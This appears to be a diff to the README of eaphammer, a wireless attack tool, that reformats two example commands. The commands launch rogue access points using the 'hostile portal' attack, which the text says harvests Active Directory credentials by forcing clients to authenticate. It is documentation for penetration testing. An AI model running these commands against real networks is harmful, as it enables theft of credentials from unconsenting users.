@@ -11,7 +11,8 @@ This attack gets you lots and lots of Active Directory credentials, simply by fo
 * **Efficient**: This is an active attack in which the attacker forces clients to authenticate. There is no waiting for a network event to occur, as with LLMNR/NBT-NS poisoning.
 
 The `--hostile-portal` flag can be used to execute a hostile portal attack, as shown in the examples below.
+```
+./eaphammer --interface wlan0 --bssid 1C:7E:E5:97:79:B1 --essid EvilC0rp --channel 6 --auth wpa --hostile-portal
 
-`./eaphammer --interface wlan0 --bssid 1C:7E:E5:97:79:B1 --essid EvilC0rp --channel 6 --auth wpa --hostile-portal`
-
-`./eaphammer --interface wlan0 --essid TotallyLegit --hw-mode n --channel 36 --auth open --hostile-portal`
+./eaphammer --interface wlan0 --essid TotallyLegit --hw-mode n --channel 36 --auth open --hostile-portal
+```
